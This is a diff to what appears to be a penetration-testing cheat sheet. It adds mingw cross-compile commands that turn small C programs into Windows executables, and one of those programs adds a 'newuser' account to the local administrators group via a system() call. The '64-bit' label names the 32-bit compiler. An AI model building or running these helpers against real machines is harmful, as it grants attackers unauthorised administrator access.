@@ -14,6 +14,10 @@
 * `return 0;`
 * `}`
 
+Compile to exe
+* Windows 64-bit target: root@kali:~# i686-w64-mingw32-gcc -o addnewuser.exe addnewuser.c
+* Windows 32-bit target: root@kali:~# i686-w64-mingw32-gcc -o addnewuser.exe addnewuser.c -lws2_32
+
 ## Add newuser to admin group
 * `vim addusertoAdmin.c`
 * `#include <stdlib.h> /* system, NULL, EXIT_FAILURE */`
@@ -23,3 +27,7 @@
 * `i=system ("net localgroup administrators newuser /add");`
 * `return 0;`
 `}`
+
+Compile to exe
+* Windows 64-bit target: root@kali:~# i686-w64-mingw32-gcc -o addusertoAdmin.exe addusertoAdmin.c
+* Windows 32-bit target: root@kali:~# i686-w64-mingw32-gcc -o addusertoAdmin.exe addusertoAdmin.c -lws2_32
